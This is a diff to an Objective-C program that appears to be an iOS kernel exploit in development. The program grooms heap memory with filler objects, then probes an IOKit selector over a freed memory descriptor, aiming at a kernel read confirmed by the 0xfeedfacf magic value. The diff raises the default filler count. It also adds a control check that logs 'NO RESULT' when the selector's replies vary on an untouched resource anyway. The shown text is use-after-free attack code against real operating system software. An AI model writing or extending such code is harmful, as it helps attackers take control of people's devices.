@@ -36,7 +36,7 @@
 #import <string.h>
 #import <unistd.h>
 
-#define P192_BUILD @"p192-reclaim-confusion-v6-method"
+#define P192_BUILD @"p192-reclaim-confusion-v8-control"
 
 typedef mach_port_t io_service_t;
 extern kern_return_t mach_vm_allocate(vm_map_t, mach_vm_address_t *, mach_vm_size_t, int);
@@ -121,7 +121,7 @@ static void p192_guards(void) {
     };
 
     /* ---- S1a: the filler pre-groom (Shape-1 by construction) ---- */
-    uint32_t nFill = 8;
+    uint32_t nFill = 32;   /* v8: default 32 (was 8); p192_fillers.txt still overrides 1..64 */
     {
         NSString *kf = [docs stringByAppendingPathComponent:@"p192_fillers.txt"];
         NSData *kd = [NSData dataWithContentsOfFile:kf];
@@ -189,11 +189,13 @@ static void p192_guards(void) {
        resource that was never detached answers the same way, that is normal
        behaviour of this selector, not a read of anything released. Filler 0
        was never detached; the victim is read here before its detach. ---- */
+    uint32_t ctlDistinct = 0;
     {
         uint32_t ctl[2] = { fillerIds[0], rid };
         const char *nm[2] = { "filler", "victim-before-detach" };
         for (int c = 0; c < 2; c++) {
             if (!ctl[c] || !rconn) continue;
+            uint64_t seen[5] = {0, 0, 0, 0, 0};
             for (int t = 0; t < 5; t++) {
                 uint64_t in[3] = { ctl[c], 0, 0x1000 };
                 uint64_t o = 0; uint32_t oc = 1; kern_return_t kr = 0;
@@ -204,6 +206,11 @@ static void p192_guards(void) {
                 } else { p192_in = 0; kr = -1; }
                 L([NSString stringWithFormat:@"  [ctl] sel36 %s rid=0x%x kr=0x%x out=0x%llx outCnt=%u",
                    nm[c], ctl[c], kr, (unsigned long long)o, oc]);
+                if (c == 0 && kr == 0) {
+                    int dup = 0;
+                    for (int q = 0; q < 5; q++) if (seen[q] == o) { dup = 1; break; }
+                    if (!dup) { seen[ctlDistinct < 5 ? ctlDistinct : 4] = o; ctlDistinct++; }
+                }
             }
         }
     }
@@ -297,6 +304,11 @@ static void p192_guards(void) {
         L([NSString stringWithFormat:@"descriptor-confusion RECEIPT: %u kernel-shaped sel36 replies "
            @"over the freed MD (band-class values above). This is occupancy-class "
            @"evidence — NOT hasKread (the gate stays kread32(kbase)==0xfeedfacf).", shaped]);
+    else if (rkr == 0 && ctlDistinct >= 4)
+        L([NSString stringWithFormat:@"NO RESULT: sel36 returned %u different values in 5 reads on a "
+           @"resource that was never detached, so its varying replies are normal behaviour of the "
+           @"selector. This probe cannot see the released descriptor; more fillers will not change that.",
+           ctlDistinct]);
     else if (rkr == 0)
         L(@"the replace/detach executed with no kernel-shaped sel36 reply — "
           @"climb the filler count (p192_fillers.txt) and re-tap");
